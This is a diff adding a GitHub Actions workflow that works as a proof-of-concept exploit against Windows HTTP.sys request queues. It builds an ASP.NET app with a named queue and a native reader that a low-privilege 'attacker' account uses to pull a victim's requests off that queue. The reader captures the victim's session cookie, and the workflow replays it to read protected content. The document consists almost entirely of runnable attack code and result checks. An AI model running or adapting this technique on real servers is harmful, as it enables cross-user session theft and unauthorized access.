@@ -1,0 +1,181 @@
+name: Windows HttpSys queue stolen-session EoP probe
+
+on:
+  push:
+    paths:
+      - '.github/workflows/win-httpsys-queue-session-eop.yml'
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  probe:
+    runs-on: windows-latest
+    timeout-minutes: 15
+    steps:
+      - name: Build queue app and reader
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          New-Item -ItemType Directory -Force C:\eop-app-src | Out-Null
+          Set-Location C:\eop-app-src
+          @'
+          <Project Sdk="Microsoft.NET.Sdk.Web">
+            <PropertyGroup>
+              <TargetFramework>net10.0</TargetFramework>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+          </Project>
+          '@ | Set-Content app.csproj -Encoding UTF8
+          @'
+          using Microsoft.AspNetCore.Server.HttpSys;
+          var builder = WebApplication.CreateBuilder(args);
+          builder.WebHost.UseHttpSys(o =>
+          {
+              o.UrlPrefixes.Add("http://localhost:8099/");
+              o.RequestQueueName = "labqueue";
+              o.RequestQueueMode = RequestQueueMode.Create;
+              o.MaxAccepts = 1;
+          });
+          var app = builder.Build();
+          var sessionToken = Guid.NewGuid().ToString("N");
+          app.MapGet("/", () => "ok");
+          app.MapGet("/login", (HttpContext ctx) =>
+          {
+              ctx.Response.Cookies.Append("session", sessionToken);
+              return "logged-in";
+          });
+          app.MapGet("/protected", (HttpContext ctx) =>
+              ctx.Request.Cookies["session"] == sessionToken
+                  ? Results.Text("VICTIM-SECRET")
+                  : Results.Unauthorized());
+          app.Run();
+          '@ | Set-Content Program.cs -Encoding UTF8
+          dotnet publish -c Release -o C:\eop-app
+          New-Item -ItemType Directory -Force C:\eop-reader-src | Out-Null
+          Set-Location C:\eop-reader-src
+          @'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net10.0</TargetFramework>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+          </Project>
+          '@ | Set-Content reader.csproj -Encoding UTF8
+          @'
+          using System.Runtime.InteropServices;
+          internal static class Program
+          {
+              [StructLayout(LayoutKind.Sequential)]
+              private struct HTTPAPI_VERSION { public ushort Major; public ushort Minor; }
+              [DllImport("httpapi.dll", CharSet = CharSet.Unicode, SetLastError = true)]
+              private static extern uint HttpInitialize(HTTPAPI_VERSION version, uint flags, IntPtr reserved);
+              [DllImport("httpapi.dll", CharSet = CharSet.Unicode, SetLastError = true)]
+              private static extern uint HttpTerminate(uint flags, IntPtr reserved);
+              [DllImport("httpapi.dll", CharSet = CharSet.Unicode, SetLastError = true)]
+              private static extern uint HttpCreateRequestQueue(HTTPAPI_VERSION version, string? name, IntPtr securityAttributes, uint flags, out IntPtr handle);
+              [DllImport("httpapi.dll", SetLastError = true)]
+              private static extern uint HttpReceiveHttpRequest(IntPtr queue, ulong requestId, uint flags, IntPtr buffer, uint bufferLength, out uint bytesReturned, IntPtr overlapped);
+              [DllImport("kernel32.dll", SetLastError = true)]
+              private static extern bool CloseHandle(IntPtr h);
+              private static void Main()
+              {
+                  var version = new HTTPAPI_VERSION { Major = 2, Minor = 0 };
+                  Console.WriteLine($"INIT={HttpInitialize(version, 0x3, IntPtr.Zero)}");
+                  uint rc = HttpCreateRequestQueue(version, "labqueue", IntPtr.Zero, 0x1, out var handle);
+                  Console.WriteLine($"OPEN={rc} handle={handle != IntPtr.Zero}");
+                  if (rc != 0 || handle == IntPtr.Zero) { HttpTerminate(0x3, IntPtr.Zero); return; }
+                  const int Count = 12;
+                  var buffers = new IntPtr[Count];
+                  var tasks = new Task[Count];
+                  var results = new (uint rc, uint bytes)[Count];
+                  for (int i = 0; i < Count; i++)
+                  {
+                      buffers[i] = Marshal.AllocHGlobal(65536);
+                      int idx = i;
+                      tasks[i] = Task.Run(() => { results[idx] = (HttpReceiveHttpRequest(handle, 0, 1, buffers[idx], 65536, out uint b, IntPtr.Zero), b); });
+                  }
+                  Task.WaitAll(tasks, TimeSpan.FromSeconds(90));
+                  int received = 0; int cookie = 0; string captured = "";
+                  for (int i = 0; i < Count; i++)
+                  {
+                      if (!tasks[i].IsCompleted) continue;
+                      var (r, bytes) = results[i];
+                      if (r != 0 || bytes == 0) continue;
+                      received++;
+                      var raw = new byte[Math.Min((int)bytes, 65536)];
+                      Marshal.Copy(buffers[i], raw, 0, raw.Length);
+                      var ascii = System.Text.Encoding.ASCII.GetString(raw);
+                      var utf16 = System.Text.Encoding.Unicode.GetString(raw);
+                      if (ascii.Contains("session=") || utf16.Contains("session="))
+                      {
+                          var m = System.Text.RegularExpressions.Regex.Match(ascii, "session=([0-9a-fA-F]{32})");
+                          if (m.Success) { cookie++; captured = m.Groups[1].Value; }
+                      }
+                  }
+                  Console.WriteLine($"RECEIVED={received} COOKIE-FOUND={cookie} CAPTURED={captured}");
+                  CloseHandle(handle);
+                  HttpTerminate(0x3, IntPtr.Zero);
+              }
+          }
+          '@ | Set-Content Program.cs -Encoding UTF8
+          dotnet publish -c Release -o C:\eop-reader
+          icacls C:\eop-reader /grant 'Users:(OI)(CI)RX' | Out-Null
+      - name: Start app and users
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          $v = 'lablowV'; $vp = 'Lv!' + [guid]::NewGuid().ToString('N').Substring(0,12) + '9a'
+          $a = 'lablowE'; $ap = 'Le!' + [guid]::NewGuid().ToString('N').Substring(0,12) + '9a'
+          net user $v $vp /add /y | Out-Null
+          net user $a $ap /add /y | Out-Null
+          Start-Service seclogon -ErrorAction SilentlyContinue
+          New-Item -ItemType Directory -Force C:\eop-pub | Out-Null
+          icacls C:\eop-pub /grant "${v}:(OI)(CI)M" | Out-Null
+          icacls C:\eop-pub /grant "${a}:(OI)(CI)M" | Out-Null
+          Set-Content C:\eop-pub\users.txt "$v|$vp|$a|$ap"
+          $app = Start-Process -FilePath dotnet -ArgumentList 'C:\eop-app\app.dll' -WorkingDirectory C:\eop-app -PassThru
+          Set-Content C:\eop-pub\app.pid $app.Id
+          for ($i=0; $i -lt 60; $i++) { try { $r = Invoke-WebRequest http://localhost:8099/ -UseBasicParsing -TimeoutSec 5; if ($r.StatusCode -eq 200) { Write-Host "APP-UP=True"; break } } catch { }; Start-Sleep -Seconds 1 }
+      - name: Victim login, attacker reads queue, stolen cookie replay
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          $u = (Get-Content C:\eop-pub\users.txt) -split '\|'
+          $v = $u[0]; $vp = $u[1]; $a = $u[2]; $ap = $u[3]
+          $vCred = New-Object System.Management.Automation.PSCredential("$env:COMPUTERNAME\$v", (ConvertTo-SecureString $vp -AsPlainText -Force))
+          $aCred = New-Object System.Management.Automation.PSCredential("$env:COMPUTERNAME\$a", (ConvertTo-SecureString $ap -AsPlainText -Force))
+          $reader = Start-Process -FilePath C:\eop-reader\reader.exe -Credential $aCred -RedirectStandardOutput C:\eop-pub\read-out.txt -RedirectStandardError C:\eop-pub\read-err.txt -PassThru
+          Set-Content C:\eop-pub\reader.pid $reader.Id
+          Start-Sleep -Seconds 3
+          $vScript = @'
+          $s = New-Object Microsoft.PowerShell.Commands.WebRequestSession
+          $r1 = Invoke-WebRequest 'http://localhost:8099/login' -WebSession $s -UseBasicParsing
+          1..20 | ForEach-Object -Parallel { Invoke-WebRequest 'http://localhost:8099/protected' -WebSession $using:s -UseBasicParsing -TimeoutSec 10 | Out-Null } -ThrottleLimit 20
+          $r2 = Invoke-WebRequest 'http://localhost:8099/protected' -WebSession $s -UseBasicParsing
+          "VICTIM-LOGIN=$($r1.StatusCode) VICTIM-PROTECTED=$($r2.StatusCode) BODY=$($r2.Content)" | Set-Content C:\eop-pub\victim-out.txt
+          '@
+          Set-Content C:\eop-pub\victim.ps1 $vScript
+          $vp1 = Start-Process -FilePath pwsh -Credential $vCred -ArgumentList '-NoProfile','-ExecutionPolicy','Bypass','-File','C:\eop-pub\victim.ps1' -Wait -PassThru
+          Get-Content C:\eop-pub\victim-out.txt -ErrorAction SilentlyContinue
+          try { Wait-Process -Id ([int](Get-Content C:\eop-pub\reader.pid)) -Timeout 120 -ErrorAction SilentlyContinue } catch { }
+          Write-Host '--- attacker reader output'
+          Get-Content C:\eop-pub\read-out.txt -ErrorAction SilentlyContinue
+          $capLine = (Get-Content C:\eop-pub\read-out.txt -ErrorAction SilentlyContinue | Select-String 'CAPTURED=' | Select-Object -Last 1).Line
+          $cap = ''
+          if ($capLine -match 'CAPTURED=([0-9a-fA-F]{32})') { $cap = $Matches[1] }
+          Write-Host "CAPTURED-TOKEN=$cap"
+          $aScript = @"
+          try { `$r = Invoke-WebRequest 'http://localhost:8099/protected' -UseBasicParsing -TimeoutSec 5 -Headers @{ Cookie = 'session=$cap' }; 'ATTACKER-STOLEN-PROTECTED=' + `$r.StatusCode + ' BODY=' + `$r.Content | Set-Content C:\eop-pub\attack-out.txt } catch { 'ATTACKER-STOLEN-ERROR=' + `$_.Exception.Message | Set-Content C:\eop-pub\attack-out.txt }
+          try { `$c = Invoke-WebRequest 'http://localhost:8099/protected' -UseBasicParsing -TimeoutSec 5 -SkipHttpErrorCheck; 'ATTACKER-NO-COOKIE=' + `$c.StatusCode | Add-Content C:\eop-pub\attack-out.txt } catch { 'ATTACKER-NO-COOKIE-ERROR=' + `$_.Exception.Message | Add-Content C:\eop-pub\attack-out.txt }
+          "@
+          Set-Content C:\eop-pub\attack.ps1 $aScript
+          $ap1 = Start-Process -FilePath pwsh -Credential $aCred -ArgumentList '-NoProfile','-ExecutionPolicy','Bypass','-File','C:\eop-pub\attack.ps1' -Wait -PassThru
+          Get-Content C:\eop-pub\attack-out.txt -ErrorAction SilentlyContinue
+          try { Stop-Process -Id (Get-Content C:\eop-pub\app.pid) -Force -ErrorAction SilentlyContinue } catch { }
+          try { Stop-Process -Id (Get-Content C:\eop-pub\reader.pid) -Force -ErrorAction SilentlyContinue } catch { }
+          Write-Host 'HTTPSYS-QUEUE-SESSION-EOP-COMPLETE'
